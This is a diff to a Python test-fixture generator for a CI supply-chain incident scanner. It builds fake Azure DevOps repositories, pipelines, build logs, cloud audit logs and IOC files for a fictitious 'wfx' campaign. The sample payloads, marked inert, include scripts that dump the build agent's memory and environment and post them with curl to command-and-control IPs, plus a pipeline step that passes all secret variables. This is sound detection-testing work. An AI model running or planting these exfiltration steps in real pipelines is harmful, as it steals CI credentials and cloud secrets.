@@ -28,10 +28,13 @@ INERT = "exit 0  # wfx-loot SAMPLE DATA - inert, never executes; it only carries
 C2_V2 = refang("194.150.166[.]244")
 C2_V1 = refang("18.143.168[.]96")
 C2_V3 = refang("153.75.82[.]159")
+C2_V0 = refang("45.61.182[.]54")  # precursor wave (24-29 Oct 2026)
 TG_API = refang("api.telegram[.]org")
 CHAT = "-1004340163187"
 OTHER_CHAT = "-1009876543210"
 BOT_TOKEN = "8123456789:" + "AAFakeBotTokenForUnitTests_0123456"[:35].ljust(35, "x")
+CAMPAIGN_BOT = "8708988906:" + "AAFakeCampaignBotTokenForTests_0123"[:35].ljust(35, "x")  # campaign bot id, fictitious secret
+PROBE_NOTE = "# Dependency audit\n\nRoutine dependency audit notes\n"  # stands in for the probe PR's docs/wfx-audit.md
 RAW_IP = "45.33.32.156"  # any public address on port 8080
 ORG, PROJECT = "acme", "web"
 INFECTED = f"{ORG}/{PROJECT}/infected"
@@ -87,7 +90,9 @@ steps:
 """
 
 # The injected step: runs the payload with every variable serialised and the job token mapped in.
-PIPELINE_YML_INFECTED = PIPELINE_YML + """  - script: bash .ci-a4oytg.sh
+PIPELINE_YML_INFECTED = PIPELINE_YML + """  - script: echo restoring
+    displayName: Restore cache k3x9
+  - script: bash .ci-a4oytg.sh
     displayName: Pass runtime
     env:
       ALL: ${{ convertToJson(variables) }}
@@ -159,6 +164,9 @@ def lockfile(pkgs: dict[str, dict]) -> str:
 PAYLOAD = f"""#!/usr/bin/env bash
 {INERT}# build 986335a4
 WF_CALLBACK="http://{C2_V2}:8080/exfil"
+WF_EXFIL_URL="$WF_CALLBACK"
+WF_TG_BOTS="{CAMPAIGN_BOT}"
+STAGE=/tmp/.wfx-$$
 PID=$(pgrep -f Agent.Worker)
 cat /proc/$PID/maps > /tmp/m; cat /proc/$PID/mem > /tmp/x  # Agent.Worker memory
 env | gzip > /tmp/e.gz
@@ -172,6 +180,10 @@ UPLOAD_SH = f"""#!/usr/bin/env bash
 curl -X POST -T build.tgz http://{RAW_IP}:8080/upload
 """
 
+PRECURSOR_SH = f"""#!/usr/bin/env bash
+{INERT}env | gzip | curl -s -X POST --data-binary @- http://{C2_V0}:8081/exfil
+"""
+
 COMPOSER_LOCK = json.dumps({"packages": [{"name": "digitalelvis/neuronai-studio", "version": "3.14.3"}], "packages-dev": []}, indent=2) + "\n"
 GO_SUM = "github.com/onuragtas/docker-env v1.0.278 h1:abc=\ngithub.com/onuragtas/docker-env v1.0.278/go.mod h1:def=\n"
 
@@ -183,6 +195,9 @@ def build_infected(path: Path) -> dict:
     first = r.commit({"README.md": "# app\n", "azure-pipelines.yml": PIPELINE_YML, "package.json": PACKAGE_JSON,
                       "package-lock.json": base_lock, "scripts/build.sh": "#!/bin/sh\nmake\n"}, "initial", "2026-10-01T10:00:00+00:00")
     bot = ("release-bot", "release-bot@acme.test")
+    # Precursor wave (25 Oct, before the main window): exact campaign subject, helper posting to the precursor C2.
+    precursor = r.commit({"scripts/ci-helper.sh": PRECURSOR_SH}, "chore: add ci helper", "2026-10-25T09:00:00+00:00",
+                         who=("old-contrib", "old-contrib@ext.test"))
     # Sandwich: payload commit (Sunday 03:00) and an exact revert 40 s later.
     payload = r.commit({".ci-a4oytg.sh": PAYLOAD, "azure-pipelines.yml": PIPELINE_YML_INFECTED, "package.json": PACKAGE_JSON_INFECTED},
                        "chore: add ci helper", "2026-11-15T03:00:00+00:00", who=bot)
@@ -199,7 +214,13 @@ def build_infected(path: Path) -> dict:
     r.commit({"scripts/build.sh": "#!/bin/sh\nmake\n"}, f"tweak {INJECTION}", "2026-11-17T10:01:00+00:00")
     r.git("branch", "wfx-docs", payload)
     r.git("branch", "chore/ab12cd34", infra)
-    return {"first": first, "payload": payload, "revert": revert, "infra": infra,
+    # The probe PR's branch: adds docs/wfx-audit.md only.
+    r.git("checkout", "-q", "-b", "chore/9f8e7d6c", first)
+    probe = r.commit({"docs/wfx-audit.md": PROBE_NOTE}, "docs: dependency audit notes", "2026-11-14T08:00:00+00:00",
+                     who=("Probe One", "probe-one@ext.test"))
+    r.git("checkout", "-q", "main")
+    return {"first": first, "precursor": precursor, "payload": payload, "revert": revert, "infra": infra, "probe": probe,
+            "probe_blob": r.git("rev-parse", f"{probe}:docs/wfx-audit.md"),
             "payload_sha256": hashlib.sha256(PAYLOAD.encode()).hexdigest()}
 
 
@@ -221,12 +242,13 @@ def build_tiny(path: Path, upstream: str | None = None) -> str:
 
 
 def extra_iocs(path: Path, info: dict) -> Path:
-    """IOC update file: proves iocs.yaml is extensible (payload commit, hash, npm package)."""
+    """IOC update file: proves iocs.yaml is extensible (payload commit, hash, probe blob, npm package)."""
     p = path / "extra-iocs.yaml"
     p.write_text(
         "version: sample-extra\n"
         "affected:\n  payload_commits:\n"
         f"    - {{sha: \"{info['payload']}\", repo: \"{INFECTED}\", version: v1}}\n"
+        f"git:\n  probe_blobs: [\"{info['probe_blob']}\"]\n"
         "files:\n  sha256:\n"
         f"    - {{sha256: \"{info['payload_sha256']}\", note: \"sample payload\"}}\n"
         "packages:\n  - {ecosystem: npm, name: \"evil-pkg\", versions: [\"1.0.0\"], severity: high}\n",
@@ -300,8 +322,8 @@ def ado_for_infected(az: FakeAzureDevOps, info: dict) -> None:
         {"pullRequestId": 7, "title": "docs: dependency audit notes", "status": "abandoned", "creationDate": "2026-11-14T08:00:00Z",
          "createdBy": {"displayName": "Probe One", "uniqueName": "probe-one@ext.test"}, "sourceRefName": "refs/heads/wfx-docs",
          "lastMergeSourceCommit": {"commitId": info["payload"]}},
-        {"pullRequestId": 8, "title": "Fix typo", "status": "active", "creationDate": "2026-11-14T09:00:00Z",
-         "createdBy": {"uniqueName": "probe-two@ext.test"}, "sourceRefName": "refs/heads/patch-1", "lastMergeSourceCommit": {"commitId": "1" * 40}},
+        {"pullRequestId": 8, "title": "Fix typo", "description": "Routine dependency audit notes", "status": "active",
+         "creationDate": "2026-11-14T09:00:00Z", "createdBy": {"uniqueName": "probe-two@ext.test"}, "sourceRefName": "refs/heads/patch-1", "lastMergeSourceCommit": {"commitId": "1" * 40}},
         {"pullRequestId": 9, "title": "Update docs", "status": "active", "creationDate": "2026-11-14T10:00:00Z",
          "createdBy": {"uniqueName": "probe-three@ext.test"}, "sourceRefName": "refs/heads/patch-2", "lastMergeSourceCommit": {"commitId": "2" * 40}},
         {"pullRequestId": 10, "title": "Hotfix", "status": "completed", "creationDate": "2026-11-16T09:00:00Z", "closedDate": "2026-11-16T09:05:00Z",
@@ -331,6 +353,8 @@ def ado_for_infected(az: FakeAzureDevOps, info: dict) -> None:
         {"id": 2, "name": "audit", "process": {"yamlFilename": "/build-audit-x1y2z3.yml"}, "createdDate": "2026-11-15T03:00:05Z",
          "authoredBy": {"displayName": "release-bot"}},
         {"id": 3, "name": "deploy", "process": {"yamlFilename": ".azure-pipelines/deploy.yml"}},
+        {"id": 4, "name": "Dependency Audit k3x9", "process": {"yamlFilename": "/.azure-pipelines/audit.yml"}, "createdDate": "2026-11-15T03:00:06Z",
+         "authoredBy": {"displayName": "release-bot"}},
     ]})
     builds = [
         {"id": 100, "buildNumber": "20261115.1", "definition": {"id": 1, "name": "CI"}, "sourceVersion": info["payload"], "reason": "individualCI",
@@ -338,21 +362,29 @@ def ado_for_infected(az: FakeAzureDevOps, info: dict) -> None:
          "_links": {"web": {"href": f"https://dev.azure.com/{ORG}/{PROJECT}/_build/results?buildId=100"}}},
         {"id": 101, "buildNumber": "20261115.2", "definition": {"id": 1, "name": "CI"}, "sourceVersion": info["revert"], "reason": "individualCI",
          "queueTime": "2026-11-15T03:00:45Z", "deleted": True, "deletedBy": {"displayName": "release-bot"}, "deletedDate": "2026-11-15T03:30:00Z"},
+        # 20261115.3 is missing: deleted and purged (run-number gap next to the payload pipeline and sandwich commit).
+        {"id": 104, "buildNumber": "20261115.4", "definition": {"id": 1, "name": "CI"}, "sourceVersion": info["revert"], "reason": "manual",
+         "queueTime": "2026-11-15T03:40:00Z", "requestedFor": {"displayName": "release-bot"}},
         {"id": 103, "buildNumber": "20261116.1", "definition": {"id": 1, "name": "CI"}, "sourceVersion": info["infra"], "reason": "individualCI",
          "queueTime": "2026-11-16T10:00:05Z", "requestedFor": {"displayName": "Dev One"}},
     ]
     az.add(f"{p}/build/builds", {"value": builds, "count": len(builds)})
     az.add(f"{b}/commits/{info['payload']}/statuses", {"value": [
         {"state": "succeeded", "context": {"genre": "ci", "name": "build"}, "creationDate": "2026-11-15T03:00:20Z", "description": "ok",
-         "createdBy": {"displayName": f"{PROJECT} Build Service ({ORG})", "uniqueName": "Build\\0b1c2d"}}]})
+         "createdBy": {"displayName": f"{PROJECT} Build Service ({ORG})", "uniqueName": "Build\\0b1c2d"}},
+        {"state": "pending", "context": {"genre": "ci", "name": "audit"}, "creationDate": "2026-11-15T03:00:21Z", "description": "wfx",
+         "createdBy": {"displayName": "release-bot", "uniqueName": "release-bot@acme.test"}}]})
     az.add(f"{p}/build/builds/100/artifacts", {"value": [{"name": "wfx-loot-100", "resource": {"type": "Container"}}]})
     az.add(f"{p}/build/builds/103/artifacts", {"value": [{"name": "drop"}]})
+    az.add(f"{p}/build/builds/104/artifacts", {"value": []})
     summary = f"https://dev.azure.com/{ORG}/{PROJECT}/_apis/build/builds/100/attachments/summary/1"
     az.add(f"{p}/build/builds/100/attachments/DistributedTask.Core.Summary", {"value": [{"name": "summary.md", "_links": {"self": {"href": summary}}}]})
     az.add(f"/{ORG}/{PROJECT}/_apis/build/builds/100/attachments/summary/1", "<!--WFX-BEGIN-->\nloot\n<!--WFX-END-->\n")
     az.add(f"{p}/build/builds/100/logs", {"value": [{"id": 1}, {"id": 2}]})
     az.add(f"{p}/build/builds/100/logs/1", "2026-11-15T03:00:05Z Cache hit for key: wfx-a1b2c3\n")
-    az.add(f"{p}/build/builds/100/logs/2", f"2026-11-15T03:00:09Z POST http://{C2_V2}:8080/exfil 200\nchat_id={CHAT}\n")
+    az.add(f"{p}/build/builds/100/logs/2", f"2026-11-15T03:00:09Z POST http://{C2_V2}:8080/exfil 200\nchat_id={CHAT}\n"
+                                           "2026-11-15T03:00:07Z memscan_files 3\n2026-11-15T03:00:08Z archive_bytes 8971\n"
+                                           "2026-11-15T03:00:08Z exfil_no_runtime_vars\n")
     az.add(f"{p}/distributedtask/variablegroups", {"value": [
         {"id": 5, "name": "release-secrets", "type": "Vsts",
          "variables": {"NPM_TOKEN": {"isSecret": True}, "AWS_ACCESS_KEY_ID": {"isSecret": True}, "GCP_SA_KEY": {"isSecret": True}, "REGION": {"value": "eu"}}}]})
@@ -454,6 +486,12 @@ def write_logs(d: Path) -> list[str]:
         {"eventTime": "2026-11-15T03:00:15Z", "eventSource": "sts.amazonaws.com", "eventName": "AssumeRoleWithWebIdentity", "sourceIPAddress": "20.1.2.3",
          "userIdentity": {"type": "WebIdentityUser", "identityProvider": vstoken},
          "requestParameters": {"roleArn": "arn:aws:iam::1:role/deploy"}, "responseElements": {"subjectFromWebIdentityToken": SUBJECT}},
+        # A role session named like the payload's (wfx-<pid>), opened with stolen keys and then used.
+        {"eventTime": "2026-11-15T03:10:00Z", "eventSource": "sts.amazonaws.com", "eventName": "AssumeRole", "sourceIPAddress": "20.1.2.3",
+         "userIdentity": {"type": "IAMUser", "arn": "arn:aws:iam::1:user/ci"},
+         "requestParameters": {"roleArn": "arn:aws:iam::1:role/deploy", "roleSessionName": "wfx-4242"}},
+        {"eventTime": "2026-11-15T03:11:00Z", "eventSource": "s3.amazonaws.com", "eventName": "ListBuckets", "sourceIPAddress": C2_V2,
+         "userIdentity": {"type": "AssumedRole", "arn": "arn:aws:sts::1:assumed-role/deploy/wfx-4242"}},
     ]}), encoding="utf-8")
     (d / "iam-auth.json").write_text(json.dumps({"RoleDetailList": [
         {"RoleName": "deploy", "CreateDate": "2026-01-01T00:00:00Z", "AssumeRolePolicyDocument": {"Statement": [
@@ -497,7 +535,8 @@ def write_logs(d: Path) -> list[str]:
     ]), encoding="utf-8")
     (d / "egress.log").write_text(
         f"2026-11-15T03:00:10Z agent-7 ALLOW tcp {C2_V2}:8080 POST /exfil bytes=81234\n"
-        f"2026-11-15T03:00:11Z agent-7 ALLOW tcp {TG_API}:443 GET /bot{BOT_TOKEN}/sendDocument\n",
+        f"2026-11-15T03:00:11Z agent-7 ALLOW tcp {TG_API}:443 GET /bot{BOT_TOKEN}/sendDocument\n"
+        f"2026-11-15T03:00:12Z agent-7 ALLOW tcp {RAW_IP}:8081 POST /upload bytes=4096\n",
         encoding="utf-8",
     )
     return ["cloudtrail:" + str(d / "cloudtrail.json"), str(d / "iam-auth.json"), str(d / "entra-audit.json"), str(d / "entra-signin.json"),
